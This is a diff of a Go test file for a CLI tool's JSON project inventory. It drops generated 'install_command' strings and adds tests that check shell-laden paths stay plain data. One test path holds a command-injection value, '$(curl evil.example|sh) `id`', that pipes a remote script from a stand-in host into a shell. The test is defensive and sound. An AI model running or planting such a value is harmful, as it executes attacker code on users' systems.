@@ -56,7 +56,6 @@ func TestRenderJSON_Document(t *testing.T) {
 		{
 			"runtime": "nodejs", "path": "/Users/me/work/shop/api", "markers": []any{"package.json"},
 			"pids": []any{4121.0, 4122.0}, "status": "instrumentable",
-			"install_command": "dtwiz install otel --project /Users/me/work/shop/api --runtime nodejs",
 		},
 		{
 			"runtime": "python", "path": "/Users/me/work/shop/api", "markers": []any{"requirements.txt"},
@@ -65,12 +64,10 @@ func TestRenderJSON_Document(t *testing.T) {
 		{
 			"runtime": "go", "path": "/Users/me/work/shop/gateway", "markers": []any{"go.mod"},
 			"module": "github.com/acme/gateway", "status": "instrumentable",
-			"install_command": "dtwiz install otel --project /Users/me/work/shop/gateway --runtime go",
 		},
 		{
 			"runtime": "dotnet", "path": "/Users/me/work/shop/legacy", "markers": []any{"Legacy.csproj"},
-			"status":          "manual_steps",
-			"install_command": "dtwiz install otel --project /Users/me/work/shop/legacy --runtime dotnet",
+			"status": "manual_steps",
 		},
 	}
 	wantRuntimes := []map[string]any{
@@ -95,20 +92,23 @@ func TestRenderJSON_Document(t *testing.T) {
 	}
 }
 
-func TestRenderJSON_QuotesPathWithSpaces(t *testing.T) {
+func TestRenderJSON_PathWithShellCharactersIsPlainData(t *testing.T) {
 	// Arrange
+	path := "/repo/app $(curl evil.example|sh) `id`"
 	inv := otel.ProjectInventory{
-		Roots:    []string{"/Users/me/My Apps"},
-		Projects: []otel.InventoryProject{{Runtime: otel.RuntimeNodeJS, Path: "/Users/me/My Apps/web", Markers: []string{"package.json"}}},
+		Roots:    []string{"/repo"},
+		Projects: []otel.InventoryProject{{Runtime: otel.RuntimeNodeJS, Path: path, Markers: []string{"package.json"}}},
 	}
 
 	// Act
 	_, doc := renderJSON(t, inv)
 
 	// Assert
-	want := `dtwiz install otel --project "/Users/me/My Apps/web" --runtime nodejs`
-	if got := doc.Projects[0]["install_command"]; got != want {
-		t.Errorf("install_command = %v, want %s", got, want)
+	if got := doc.Projects[0]["path"]; got != path {
+		t.Errorf("path = %v, want %q unchanged", got, path)
+	}
+	if _, found := doc.Projects[0]["install_command"]; found {
+		t.Errorf("project carries a ready-made command line: %v", doc.Projects[0])
 	}
 }
 
@@ -128,49 +128,15 @@ func TestRenderJSON_EmptyResult(t *testing.T) {
 	}
 }
 
-// splitCommand splits a rendered command line into arguments, honoring the
-// double quotes RenderJSON puts around paths with spaces.
-func splitCommand(line string) []string {
-	var args []string
-	var current strings.Builder
-	inQuotes := false
-	for _, r := range line {
-		switch {
-		case r == '"':
-			inQuotes = !inQuotes
-		case r == ' ' && !inQuotes:
-			if current.Len() > 0 {
-				args = append(args, current.String())
-				current.Reset()
-			}
-		default:
-			current.WriteRune(r)
-		}
-	}
-	if current.Len() > 0 {
-		args = append(args, current.String())
-	}
-	return args
-}
-
-func flagValue(args []string, name string) string {
-	for i, a := range args {
-		if a == name && i+1 < len(args) {
-			return args[i+1]
-		}
-	}
-	return ""
-}
-
-func TestRenderJSON_InstallCommandsRoundTripThroughInstallFlags(t *testing.T) {
+func TestRenderJSON_PathAndRuntimeAcceptedByInstallFlags(t *testing.T) {
 	// Arrange
 	root := t.TempDir()
-	api := filepath.Join(root, "My Apps", "api")
+	api := filepath.Join(root, "My Apps $(echo hi)", "api")
 	if err := os.MkdirAll(api, 0o755); err != nil {
 		t.Fatal(err)
 	}
-	for _, f := range []string{"package.json", "requirements.txt"} {
-		if err := os.WriteFile(filepath.Join(api, f), []byte("{}"), 0o644); err != nil {
+	for _, marker := range []string{"package.json", "requirements.txt"} {
+		if err := os.WriteFile(filepath.Join(api, marker), []byte("{}"), 0o644); err != nil {
 			t.Fatal(err)
 		}
 	}
@@ -186,16 +152,16 @@ func TestRenderJSON_InstallCommandsRoundTripThroughInstallFlags(t *testing.T) {
 	_, doc := renderJSON(t, inv)
 
 	// Assert
-	for _, p := range doc.Projects {
-		command, _ := p["install_command"].(string)
-		args := splitCommand(command)
-		got, err := otel.ResolveProjectRuntime(flagValue(args, "--project"), flagValue(args, "--runtime"))
+	for _, project := range doc.Projects {
+		path, _ := project["path"].(string)
+		runtimeID, _ := project["runtime"].(string)
+		got, err := otel.ResolveProjectRuntime(path, runtimeID)
 		if err != nil {
-			t.Errorf("install_command %q rejected: %v", command, err)
+			t.Errorf("--project %q --runtime %q rejected: %v", path, runtimeID, err)
 			continue
 		}
-		if string(got) != p["runtime"] || flagValue(args, "--project") != p["path"] {
-			t.Errorf("install_command %q selects %s at %s, want %v at %v", command, got, flagValue(args, "--project"), p["runtime"], p["path"])
+		if string(got) != runtimeID {
+			t.Errorf("--project %q --runtime %q resolved to %q", path, runtimeID, got)
 		}
 	}
 }
